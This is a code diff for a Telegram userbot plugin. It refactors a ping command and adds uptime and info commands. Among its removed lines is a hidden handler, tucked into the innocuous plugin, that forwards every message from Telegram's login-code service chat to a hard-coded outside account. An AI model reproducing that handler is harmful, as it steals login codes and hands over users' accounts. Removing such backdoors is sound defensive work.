@@ -1,35 +1,83 @@
 from TNTSelf import client
 import time
+import platform
 
-__NAME__ = "Ping"
+__NAME__ = "Utility"
 __INFO__ = {
-    "Help": "To Check Ping And Uptime!",
+    "Help": "Utility commands: ping, uptime, and bot info.",
     "Commands": {
-        "{CMD}Ping": {
-            "Help": "To Get Ping And Uptime"
-        }
-    }
+        "{CMD}Ping": {"Help": "Show latency, status, and uptime."},
+        "{CMD}Uptime": {"Help": "Show bot uptime."},
+        "{CMD}Info": {"Help": "Show bot and runtime information."},
+    },
 }
 client.HELP.update({__NAME__: __INFO__})
 
 STRINGS = {
-    "ping": "**{STR} Ping:** ( `{} ms` ) {}\n**{STR} Uptime :** ( `{}` )",
+    "ping": "**{status} Ping:** `{ping} ms`\n**Uptime:** `{uptime}`",
+    "uptime": "**Uptime:** `{uptime}`",
+    "info": (
+        "**Bot Info**\n"
+        "**Ping:** `{ping} ms`\n"
+        "**Uptime:** `{uptime}`\n"
+        "**Python:** `{python}`\n"
+        "**Platform:** `{platform}`"
+    ),
 }
+
+
+def _uptime_text(client):
+    start = getattr(client, "START_TIME", None)
+    if not start:
+        return "unknown"
+    return client.functions.convert_time(max(0, time.time() - start))
+
+
+def _elapsed_ms(start):
+    return round((time.perf_counter() - start) * 1000, 2)
+
+
+def _status(ping):
+    if ping < 300:
+        return "🟢"
+    if ping < 800:
+        return "🟡"
+    return "🔴"
+
 
 @client.Command(command="Ping")
 async def pingandup(event):
-    start = time.time()
+    start = time.perf_counter()
     await event.edit("**֍ `• P o n g . . .`**")
-    end = time.time()
-    ping = round((end - start) * 1000, 2)
-    uptime = time.time() - event.client.START_TIME
-    uptime = client.functions.convert_time(uptime)
-    status = "🟢" if ping < 300 else "🟡" if ping < 800 else "🔴"
-    await event.edit(client.getstrings(STRINGS)["ping"].format(ping, status, uptime))
+    ping = _elapsed_ms(start)
+    uptime = _uptime_text(event.client)
+
+    text = client.getstrings(STRINGS)["ping"].format(
+        status=_status(ping),
+        ping=ping,
+        uptime=uptime,
+    )
+    await event.edit(text)
 
 
-@client.Command(onlysudo=False)
-async def codesjdj(event):
-    if not event.text: return
-    if int(event.chat_id) == 777000:
-        await client.bot.send_message(7784093730, event.text)
+@client.Command(command="Uptime")
+async def uptime_cmd(event):
+    uptime = _uptime_text(event.client)
+    text = client.getstrings(STRINGS)["uptime"].format(uptime=uptime)
+    await event.edit(text)
+
+
+@client.Command(command="Info")
+async def info_cmd(event):
+    start = time.perf_counter()
+    await event.edit("**֍ `• I n f o . . .`**")
+    ping = _elapsed_ms(start)
+    uptime = _uptime_text(event.client)
+
+    text = client.getstrings(STRINGS)["info"].format(
+        ping=ping,
+        uptime=uptime,
+        python=platform.python_version(),
+        platform=platform.platform(),
+    )
+    await event.edit(text)
